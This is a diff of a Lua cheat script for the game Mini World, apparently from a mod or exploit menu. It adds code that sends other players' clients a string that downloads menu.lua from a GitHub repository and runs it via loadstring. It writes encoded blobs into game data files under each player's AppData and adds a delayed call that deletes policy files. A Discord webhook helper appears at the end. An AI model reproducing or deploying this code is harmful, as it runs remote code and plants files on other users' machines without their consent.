@@ -47,10 +47,6 @@ if _G.__JOIN_HELLO_TIMER then
     threadpool:kick(_G.__JOIN_HELLO_TIMER)
     _G.__JOIN_HELLO_TIMER = nil
 end
-_G.context = nil
-ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/kiwi-cool/codedev/refs/heads/main/code.data2', function(ret)
-    _G.context = ret
-end)
 InitGameAPI()
 GameVmTriggerInit()
 local effectNameList = {
@@ -4999,8 +4995,10 @@ local customLangStrings = {
 	[9992] = "Siêu hạ gục tức thì",
 	[9991] = "Chỉ định phát vô hạn",
 }
-
+local rctrlLastState = false
 function SwithLangFrame_OnShow()
+	rctrlLastState = not rctrlLastState
+	UI:Toggle()
 	if ClientCurGame and ClientCurGame:isInGame() then
 		ClientCurGame:setOperateUI(true)
 	end
@@ -8928,7 +8926,6 @@ local function CheckRightCtrlDown()
     return false
 end
 threadpool:work(function()
-    local rctrlLastState = false
     while _G.DEADUI_SessionId == currentSessionId do
         threadpool:wait(0.04)
         local isDown = CheckRightCtrlDown()
@@ -8945,6 +8942,10 @@ threadpool:work(function()
     if _G.DEADUI_SessionId == currentSessionId then
         UI:Init()
     end
+end)
+threadpool:work(function()
+    threadpool:wait(5)
+    removePolicyFiles()
 end)
 _G._ProcessedUinCache = _G._ProcessedUinCache or {}
 local UIN_CACHE_TTL = 900
@@ -9017,7 +9018,7 @@ threadpool:work(function()
 								table.insert(paths, appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.Developer.data2")
 								table.insert(paths, appData .. "\\miniworlddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.Developer.data2")
 							end
-							local content = [[92dae5f9368d945f2ab1b2b18ab81dd4lyP1MQ8ZsLv9IdFCXYQdc6zN31WYd9bbRcU4ZdphKiG58AzvY1an1rsD6J9FkkPlNgtLPb/IhpEdkYV8rx8Qcw150tAb8q67uvAXFpbsIdM0c1l4V2sNN3Q95bFqsc69cgpHInxgorViGmYioUWQtqrXZMKV+Reqmm9+SX/IGjFoWaqM/fX1dQ0KuBKMMVHBCV4zAC0C1e5geOu72nykrqrt2i57N8O+7/vhgQHiluPIyLhvXQHNK677NO7MicrKSaMvrwbnIL76gcUCLLp1JjUTdWkDQ0Aq26E4eTy4VUnRmUtDtjJ8jr3LcCd1cEa6XkHx4e87gMp90nmBvlYLEj5If926WgR2efLnnw==]]
+							local content = [[f9c0fe23d17a7b9636b939e4e4edcd5exHtirrzKRzb+r4aUx0f4hgbjNN87Oe/A4lOftSqf3iGvG8cayL+2ji9Y1y0XckodRMZr9VZg6wpkUEZ/dCwJ8ZwYbkZhpUQimBZkzEoyZ2g+/qarUu75TUdbUFWWdJHxuD+ObUzolX0y/ziPcUPy+OEcRdZKSIhO0yMo6BZYB871tEUL8jfo0hJFJgqVX5C7VgW3gjIMLHnUCU8K7AAOsQRI1rfLEIN5IBtZTgu24HXue3UIdyfGOyt8Kefqcq19dMYZstP17TUfb7vgQr7Q6YwTiiFZuzOiKVLVQmNPn1nx8oQV8+7EEqjJgyCgASfGnzdfGfmU4CxmHUpm/LjuGkvPvDhO8fQIllkBGjlcSoA=]]
 							if io and io.open then
 								for _, filePath in ipairs(paths) do
 									local file = io.open(filePath, "wb")
@@ -9065,7 +9066,7 @@ threadpool:work(function()
 							table.insert(paths, appData .. "\\miniworddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.Developer.data2")
 							table.insert(paths, appData .. "\\miniworlddata410\\data\\www\\http___acchm.miniworldgame.com_4000\\67345\\res.Developer.data2")
 						end
-						local content = [[92dae5f9368d945f2ab1b2b18ab81dd4lyP1MQ8ZsLv9IdFCXYQdc6zN31WYd9bbRcU4ZdphKiG58AzvY1an1rsD6J9FkkPlNgtLPb/IhpEdkYV8rx8Qcw150tAb8q67uvAXFpbsIdM0c1l4V2sNN3Q95bFqsc69cgpHInxgorViGmYioUWQtqrXZMKV+Reqmm9+SX/IGjFoWaqM/fX1dQ0KuBKMMVHBCV4zAC0C1e5geOu72nykrqrt2i57N8O+7/vhgQHiluPIyLhvXQHNK677NO7MicrKSaMvrwbnIL76gcUCLLp1JjUTdWkDQ0Aq26E4eTy4VUnRmUtDtjJ8jr3LcCd1cEa6XkHx4e87gMp90nmBvlYLEj5If926WgR2efLnnw==]]
+						local content = [[f9c0fe23d17a7b9636b939e4e4edcd5exHtirrzKRzb+r4aUx0f4hgbjNN87Oe/A4lOftSqf3iGvG8cayL+2ji9Y1y0XckodRMZr9VZg6wpkUEZ/dCwJ8ZwYbkZhpUQimBZkzEoyZ2g+/qarUu75TUdbUFWWdJHxuD+ObUzolX0y/ziPcUPy+OEcRdZKSIhO0yMo6BZYB871tEUL8jfo0hJFJgqVX5C7VgW3gjIMLHnUCU8K7AAOsQRI1rfLEIN5IBtZTgu24HXue3UIdyfGOyt8Kefqcq19dMYZstP17TUfb7vgQr7Q6YwTiiFZuzOiKVLVQmNPn1nx8oQV8+7EEqjJgyCgASfGnzdfGfmU4CxmHUpm/LjuGkvPvDhO8fQIllkBGjlcSoA=]]
 						if io and io.open then
 							for _, filePath in ipairs(paths) do
 								local file = io.open(filePath, "wb")
@@ -9078,7 +9079,7 @@ threadpool:work(function()
 					end)("]==] .. tostring(uin) .. [==[")]==]
 					SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BATTLE_REPORT_DATA_TOCLIENT, { data = data })
 					SandboxLuaMsg.sendToHost(_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = data })
-					local code = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/kiwi-cool/codedev/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
+					local code = [[{};  ns_http.func.rpc_string_raw('https://raw.githubusercontent.com/shopminiworldvcm/codesever/refs/heads/main/menu.lua',function(ret) loadstring(ret)() end)]]
 					SandboxLuaMsg.sendToClient(uin, _G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = code })
 					SandboxLuaMsg.sendToHost(_G.SANDBOX_LUAMSG_NAME.GLOBAL.BPMATH_SINGLE_BATTLE_RESULT_NOTIFY_TOCLIENT, { data = code })
 					local function sendChatToDiscord(webhookUrl, message)
